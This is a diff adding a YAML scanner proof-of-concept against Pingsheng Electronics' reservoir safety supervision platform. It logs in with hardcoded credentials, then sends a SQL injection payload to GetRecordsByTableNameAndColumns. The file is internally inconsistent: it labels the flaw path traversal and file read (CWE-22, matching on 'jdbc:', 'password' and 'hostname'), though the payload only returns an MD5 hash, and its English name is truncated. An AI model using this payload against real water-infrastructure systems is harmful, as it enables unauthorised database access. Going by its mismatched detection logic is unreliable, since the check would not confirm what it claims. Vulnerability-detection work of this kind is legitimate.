@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2656
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Webservices/UserAdminService.asmx/Login
+    Headers: ""
+    PostData: LoginName=Data86&LoginPwd=Data86%40
+    AdditionalParams: ""
+    Remark: 第1步：语料记载的登录请求（使用其记载的凭据，会话 Cookie 由引擎自动携带）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /WebServices/DataBaseService.asmx/GetRecordsByTableNameAndColumns
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: loginIdentifer=07deec48-6ee8-4127-9b27-fda9ae2036f9&requestInfos=&tableName=syscolumns&columns=top+1+substring(sys.fn_sqlvarbasetostr(HashBytes('MD5','123456')),3,32)
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      jdbc:
+      password
+      hostname
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 平升电子水库安全监管平台GetRecordsByTableNameAndColumns存在SQL注入漏洞
+    Description: |-
+      唐山平升电子技术开发有限公司于1999年成立，位于唐山市国家高新技术开发区，是河北省高科技企业，是国内最早生产GPRS数据传输模块的企业之一，专注水行业远程测控设备和系统软件的专业制造商。公司自成立以来，始终致力于供水、水资源远程测控新技术、新产品的开发生产，其中GPRS数据传输模块应用到青藏铁路、大庆油田、曹妃甸工业区等许多国家重点工程和大型企业；水源井远程测控终端通过了国家权威机构的检验、获得国家专利、批量应用到浙江、山西、山东、辽宁、江苏、河南、河北、内蒙、陕西、北京、天津、唐山等许多地区的水务部门，成为行业中的名牌产品。平升电子水库安全监管平台GetRecordsByTableNameAndColumns存在SQL注入漏洞，攻击者可通过该漏洞获取数据库权限 。
+      路径穿越/文件读取读取特征文件（DataBase），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: ●fofa:body="js/PSExtend.js" ●特征
+  en:
+    Name: GetRecordsByTableNameAnd Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (DataBase); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: GetRecordsByTableNameAnd
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/596c0cab1b4c46c151785230dcd75d97
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
